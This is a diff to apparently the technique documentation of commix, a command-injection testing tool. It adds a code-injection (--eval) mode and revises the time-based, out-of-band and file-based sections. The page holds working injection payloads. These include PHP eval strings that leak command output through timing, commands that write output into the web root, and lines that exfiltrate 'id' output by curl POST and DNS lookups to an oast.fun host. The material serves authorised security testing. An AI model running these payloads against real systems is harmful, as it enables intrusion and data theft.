@@ -5,15 +5,30 @@
 | Type                     | Technique                  | Output Access               | Speed       | Requirements                             |
 |--------------------------|----------------------------|-----------------------------|-------------|-------------------------------------------|
 | Results-Based            | Classic                    | Direct (in response)        | Fast        | Output must be reflected                  |
-| Results-Based            | Dynamic Code Evaluation    | Direct (in response)       | Fast        | Output must be reflected                  |
+| Results-Based            | Dynamic Code Evaluation    | Direct (in response)       | Fast        | Output reflected; asked for with `--eval` |
 | Results-Based            | Shellshock Module          | Direct (via env vars)        | Fast        | Bash-based CGI or similar setup           |
 | Blind                    | Time-Based                 | Indirect (via timing)       | Slow        | Delay observable in response time         |
 | Blind                    | Out-of-Band                | Indirect (via own server)   | Fast        | Target able to reach out, over HTTP(S) or DNS |
-| Semi-Blind               | File-Based                 | Indirect (via file)         | Moderate    | Writable directory and file access        |
+| Blind                    | File-Based                 | Indirect (via file)         | Moderate    | Writable directory and file access        |
 
 Where the output file is written - the web server's document root or a temporary directory such as
 `/tmp` - is a mechanism of the file-based technique, not a technique of its own. Both are reported
 as `File-based` and both are selected with `--technique=f`.
+
+### Two separate choices: what is injected into, and how execution is proven
+
+A technique in the table above says **how execution is proven** - reflected output, a delay, a file,
+a request to a server of your own. What is injected into is a separate choice: a shell the parameter
+is spliced into, or a string the target evaluates as code. `--eval` makes the second one, and the two
+compose, so a technique letter can be given either sink:
+
+| Sink                          | `--technique=c`                | `--technique=t`             | `--technique=f`                 |
+|-------------------------------|--------------------------------|-----------------------------|---------------------------------|
+| Shell (default)               | Results-based command injection | Blind command injection     | Blind command injection         |
+| Evaluated code (with `--eval`) | Results-based code injection    | Blind code injection        | Blind code injection            |
+
+The out-of-band technique carries whichever sink it is given. Anything else `--technique` names is
+tested against the shell only, and commix says so rather than testing nothing.
 
 Every technique works against both Unix-like and Windows targets. What changes is the payload:
 cmd.exe chains commands on `&`, `&&`, `|` and `||` only, expands no arithmetic inside an argument,
@@ -85,6 +100,14 @@ argument of the target's own command, not a command of ours.
 
 #### 2. Dynamic Code Evaluation
 
+> Code injection is not command injection, and commix does not test for it unless asked: pass
+> `--eval` (optionally naming a language, e.g. `--eval="php"`). Where the heuristic test sees a
+> parameter reaching an evaluation function and the switch was not given, commix says so and asks.
+> The switch chooses what is injected into; `--technique` still chooses how execution is proven,
+> and the two combine. This section covers the results-based pairing; the time-based and file-based
+> ones are described under their own techniques below.
+
+
 The **Dynamic Code Evaluation** technique targets applications that unsafely execute user-supplied input by leveraging built-in language functions designed to evaluate or execute code strings at runtime. Common functions vulnerable to this abuse include `eval()`, `assert()`, `exec()`, and others that parse and run code dynamically within the application’s interpreter environment.
 
 When user input is passed directly and unsafely to these functions without proper validation or sanitization, it allows attackers to inject and execute arbitrary code, leading to full control over the application’s runtime behavior. Unlike traditional command injection, which relies on shell metacharacters and external shell command execution, this technique operates **within the language interpreter itself**, often bypassing standard command parsing and escaping mechanisms.
@@ -115,7 +138,7 @@ This technique uniquely combines elements of both command injection and code inj
 
 ##### On Unix-like and on Windows targets
 
-The sink is the same - the application's own interpreter - but the commands inside it are the target
+The place reached is the same - the application’s own interpreter - but the commands inside it are the target
 shell's. On a Unix-like target the parts are chained inside one backtick expression, or concatenated
 as separate ones:
 
@@ -228,6 +251,32 @@ Two further details follow from cmd.exe's `IF`:
   holds, so the ordinal is worked out on the target - `[int][char](...)` in PowerShell - and the
   comparison is numeric.
 
+##### Against an evaluation sink (`--eval`)
+
+Nothing comes back from a blind evaluation sink either, so the same question is put to the language
+instead of to the shell: the command runs inside the string being evaluated, the language measures
+its output, and the delay is conditional on the measurement.
+
+```php
+test{${sleep(5*(6==strlen(rtrim(`echo SSJHFA`))))}}
+```
+
+Three things follow from the measuring happening in the interpreter rather than the shell:
+
+- **A payload that reached the sink but read nothing does not delay.** That is the same guard
+  against a false positive that the command payloads get from comparing a marker back.
+- **One payload serves both operating systems.** `strlen` and `ord` answer the same on either, and
+  the shell underneath is only ever asked to run the command - where a command payload needs an
+  entirely separate cmd.exe form, this one needs none.
+- **Trailing newlines are dropped.** A shell's command substitution drops them, so `rtrim` makes the
+  length reported here the length every other technique reports for the same command.
+
+Characters are recovered the same way, one comparison at a time:
+
+```php
+test{${sleep(5*(76<=ord(substr(rtrim(`uname`),0,1))))}}
+```
+
 Although slower due to its indirect nature, this technique is effective in **highly restrictive environments** where output channels are blocked or sanitized.
 
 #### 2. Out-of-Band Technique (Blind)
@@ -311,9 +360,8 @@ test;(id)|curl -s --data-binary @- https://7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oas
 
 Where only name resolution leaves the host, the output travels **in the query names themselves**. It
 is hex-encoded (a DNS label holds letters, digits and hyphens only), cut into 60-character chunks,
-and each chunk is asked for as `<index>-<total>.<chunk>.<payload host>`, so the pieces can be put
-back in order and the last one is recognised as the last. A resolver is free to change the case of
-what it forwards, which hex survives.
+and each chunk is asked for as `<index>.<chunk>.<payload host>`, so the pieces can be put back in
+order. A resolver is free to change the case of what it forwards, which hex survives.
 
 Like every other payload, this one uses **only the separator under test**. Where that separator ends
 a statement, the chunks go out from a loop, which knows how many there are and says so in every
@@ -331,6 +379,12 @@ becomes the label separator:
 test&(id)|od -An -v -tx1|tr -d ' \n'|fold -w60|cat -n|tr -d ' '|tr '\t' '.'|xargs -I{} env H=7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun sh -c 'nslookup $0.$H||getent hosts $0.$H||host $0.$H||ping -c1 $0.$H' {} #
 ```
 
+Only the first of the two can count its own chunks, so only its labels carry a total, as
+`<index>-<total>`. Where a total arrives, the retrieval stops the moment that many chunks are in;
+where none does, it stops once a poll brings nothing new. Either way a break in the numbering is
+what says a chunk never arrived, and the output is reported as incomplete rather than returned as
+though it were whole.
+
 The name travels through the environment and the chunk as an argument because a BSD `xargs` refuses
 to build a replaced argument longer than 255 bytes, which the lookup chain alone exceeds. This form
 carries no total, so the reading end waits out its window and reassembles what arrived.
@@ -345,7 +399,7 @@ Either way this is the practical difference from the time-based technique, which
 requests per character and cannot preserve the original formatting - a short command's output comes
 back in one or two requests, and `--os-shell` is usable over DNS alone.
 
-The same channel confirms command injection, dynamic code evaluation sinks, and the Shellshock module,
+The same channel confirms command injection, code injection, and the Shellshock module,
 including blind variants where the classic detection has nothing to match on. It also backs the
 heuristic test: the results-based one reads its answer out of the response and is therefore blind to
 exactly the points this technique exists for.
@@ -353,17 +407,10 @@ exactly the points this technique exists for.
 The technique is **opt-in**, since by default it involves a public third-party server. See `--oob` and
 `--oob-server` in the [[Usage]] page.
 
----
+#### 3. File-Based Technique (Blind)
 
-### Semi-Blind Injections
-
-Semi-blind command injections represent a middle ground between classic results-based and blind injection techniques. In these scenarios, the command output is **not directly returned** in the HTTP response, but attackers find alternative ways to retrieve or infer the results.
-
-### Commix supports the following semi-blind injection techniques:
-
-#### 1. File-Based Technique (Basic Semi-Blind)
-
-This approach involves **redirecting the output of injected commands to a file on the server’s filesystem**. The attacker then attempts to access this file through the web server or other available means. This technique is effective when the application suppresses direct output but allows writing files to a location served by the web server.
+The command output is **not directly returned** in the HTTP response, so it is retrieved through a
+file the target writes instead of through the response itself. This approach involves **redirecting the output of injected commands to a file on the server’s filesystem**. The attacker then attempts to access this file through the web server or other available means. This technique is effective when the application suppresses direct output but allows writing files to a location served by the web server.
 
 ```bash
 ; whoami > /var/www/html/output.txt
@@ -375,11 +422,19 @@ If the file is served by the web server, the attacker can retrieve it with:
 http://target/output.txt
 ```
 
-This technique bridges the gap between blind and classic injections and is useful when:
+The technique is useful when:
 
 - Output is suppressed in the HTTP response
 - Filesystem write access is available
 - Static file retrieval is possible
+
+The file is what the command output is read from, so it stays on the target while the run needs it.
+At the end commix offers to delete it, whatever the run was asked to do with it - and its full path
+is named either way, so nothing is left where you did not see it:
+
+```
+[info] Files left behind: /var/www/html/OUT.txt.
+```
 
 ##### On Unix-like and on Windows targets
 
@@ -403,7 +458,19 @@ application that appends anything of its own after the parameter - a closing quo
 - would otherwise append it *inside* that filename. cmd.exe has no comment character, but `rem`
 ignores whatever follows it. On a Unix-like target the same job is done by ` #`.
 
-##### 2. File-Based via a temporary directory
+##### Against an evaluation sink (`--eval`)
+
+The command still writes its output to a file that is then fetched over HTTP - what changes is only
+how the command is reached: through the string the target evaluates rather than through a shell the
+parameter is spliced into. The redirection is the shell's own, so one payload serves either
+operating system and there is no separate Windows form:
+
+```php
+test{${`echo TAG >/var/www/html/OUT.txt`}}
+test{${`whoami >/var/www/html/OUT.txt`}}
+```
+
+##### File-Based via a temporary directory
 
 When the web root (e.g., `/var/www/`) is **not writable**, the attacker can use temporary directories like:
 
@@ -431,6 +498,23 @@ test;FIR=$(echo KEATOU >/tmp/KTMUXL.txt);FIR=$(cat /tmp/KTMUXL.txt);FIR1=${#FIR}
 
 By adjusting the comparison and measuring delays, the contents are recovered
 **character-by-character**, even when the file cannot be accessed directly.
+
+##### Against an evaluation sink (`--eval`)
+
+The same two steps, asked of the language instead of the shell - the write and the measurement
+joined by the language's own concatenation operator, so both happen inside the one expression:
+
+```php
+test{${`echo KEATOU >/tmp/KTMUXL.txt`.sleep(5*(6==strlen(rtrim(`cat /tmp/KTMUXL.txt`))))}}
+```
+
+Because the language indexes the text itself, the file keeps the command's output as it was
+written. Nothing rewrites it as a list of decimals first, and nothing on the target is asked for
+beyond a redirect and a `cat`:
+
+```php
+test{${sleep(5*(76<=ord(substr(rtrim(`cat /tmp/KTMUXL.txt`),0,1))))}}
+```
 
 ##### On Windows targets
 
